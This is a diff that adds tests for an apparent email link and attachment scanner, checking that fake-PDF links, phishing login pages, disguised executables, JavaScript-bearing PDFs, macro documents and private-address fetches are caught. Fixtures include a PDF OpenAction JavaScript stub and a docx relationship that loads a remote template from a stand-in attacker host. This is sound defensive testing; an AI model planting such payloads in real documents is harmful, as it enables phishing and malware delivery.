@@ -1482,3 +1482,102 @@ def test_normal_html_link_without_file_lie_is_not_held():
     assert "file_link_mismatch" not in codes
     assert "dangerous_link" not in codes
     assert r["verdict"] == "OK"
+
+
+# --- safe link inspection and Office document checks ---
+
+def test_link_that_promises_pdf_but_opens_html_page_is_held():
+    from hold.linkscan import inspect_link
+    def fake(url):
+        return {"status": 200, "headers": {"content-type": "text/html"}, "truncated": False,
+                "body": b"<!doctype html><html><body><h1>Download Adobe Installer</h1><script>alert(1)</script></body></html>"}
+    r = inspect_link("https://example.com/offer", text="Offer letter.pdf", sender_domain="acme.com", fetch=fake)
+    assert any(f["code"] == "link_fake_file" and f["severity"] == "high" for f in r["findings"])
+
+
+def test_link_to_password_page_on_unknown_domain_is_flagged():
+    from hold.linkscan import inspect_link
+    def fake(url):
+        return {"status": 200, "headers": {"content-type": "text/html"}, "truncated": False,
+                "body": b"<html><body><form><input type=\"email\" name=\"user\"><input type=\"password\" name=\"pass\"></form></body></html>"}
+    r = inspect_link("https://example.org/login", text="Check your account", sender_domain="acme.com", fetch=fake)
+    assert any(f["code"] == "link_login_page" and f["severity"] == "medium" for f in r["findings"])
+    # A normal link to the same company's own login page is not flagged.
+    r2 = inspect_link("https://example.org/login", text="Sign in", sender_domain="example.org", fetch=fake)
+    assert not r2["findings"]
+
+
+def test_google_drive_document_viewer_page_is_not_flagged():
+    from hold.linkscan import inspect_link
+    def fake(url):
+        return {"status": 200, "headers": {"content-type": "text/html"}, "truncated": False,
+                "body": b"<!doctype html><html><body><input type=\"password\" name=\"password\"></body></html>"}
+    r = inspect_link("https://drive.google.com/file/d/abc/view", text="Offer letter.pdf", sender_domain="acme.com", fetch=fake)
+    assert not r["findings"]
+
+
+def test_link_downloading_program_named_pdf_is_held():
+    from hold.linkscan import inspect_link
+    def fake(url):
+        return {"status": 200, "headers": {"content-type": "application/octet-stream",
+                                           "content-disposition": 'attachment; filename="Offer.pdf"'},
+                "truncated": False, "body": b"MZ\x90\x00fake windows program bytes"}
+    r = inspect_link("https://example.org/download", text="Offer.pdf", sender_domain="acme.com", fetch=fake)
+    assert any(f["code"] == "link_file_malware" and f["severity"] == "high" for f in r["findings"])
+
+
+def test_link_downloading_pdf_with_javascript_is_held():
+    from hold.linkscan import inspect_link
+    def fake(url):
+        return {"status": 200, "headers": {"content-type": "application/pdf"}, "truncated": False,
+                "body": b"%PDF-1.4\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert(1)) >> >>\n%%EOF"}
+    r = inspect_link("https://example.org/offer.pdf", text="Offer.pdf", sender_domain="acme.com", fetch=fake)
+    assert any(f["code"] == "link_file_malware" and f["severity"] == "high" for f in r["findings"])
+
+
+def test_clean_pdf_download_is_not_flagged():
+    from io import BytesIO
+    from reportlab.pdfgen import canvas
+    from hold.linkscan import inspect_link
+    buf = BytesIO(); c = canvas.Canvas(buf); c.drawString(72, 720, "Clean invoice"); c.save()
+    pdf = buf.getvalue()
+    def fake(url):
+        return {"status": 200, "headers": {"content-type": "application/pdf"}, "truncated": False, "body": pdf}
+    r = inspect_link("https://example.org/invoice.pdf", text="Invoice.pdf", sender_domain="acme.com", fetch=fake)
+    assert not r["findings"]
+    assert r["checked"] is True
+
+
+def test_private_and_odd_port_links_are_never_fetched():
+    from hold.linkscan import inspect_link
+    calls = []
+    def fake(url):
+        calls.append(url)
+        return {"status": 200, "headers": {"content-type": "text/html"}, "body": b"<html></html>"}
+    for url in ("http://127.0.0.1/admin", "http://localhost:8000/", "http://169.254.169.254/latest", "http://example.com:8080/x"):
+        r = inspect_link(url, text="Click", sender_domain="acme.com", fetch=fake)
+        assert r["checked"] is False
+    assert calls == []
+
+
+def test_clean_docx_with_macro_hidden_and_external_template():
+    from io import BytesIO
+    import zipfile
+    from hold.filescan import scan_attachment
+    def make(entries):
+        buf = BytesIO()
+        with zipfile.ZipFile(buf, "w") as z:
+            for name, data in entries.items():
+                z.writestr(name, data)
+        return buf.getvalue()
+    clean = make({"word/document.xml": "<w:document>Hello</w:document>",
+                  "[Content_Types].xml": "<Types/>"})
+    sc = scan_attachment("Offer.docx", "application/vnd.openxmlformats-officedocument.wordprocessingml.document", clean)
+    assert sc["safe"] and not sc["findings"]
+    macro = make({"word/document.xml": "<w:document/>", "word/vbaProject.bin": b"macro"})
+    sc2 = scan_attachment("Offer.docx", "", macro)
+    assert any(f["code"] == "macro_document" and f["severity"] == "high" for f in sc2["findings"])
+    template = make({"word/document.xml": "<w:document/>",
+                     "word/_rels/settings.xml.rels": '<Relationships><Relationship Id="r1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="http://evil.example/evil.dotm" TargetMode="External"/></Relationships>'})
+    sc3 = scan_attachment("Offer.docx", "", template)
+    assert any(f["code"] == "external_template" and f["severity"] == "high" for f in sc3["findings"])
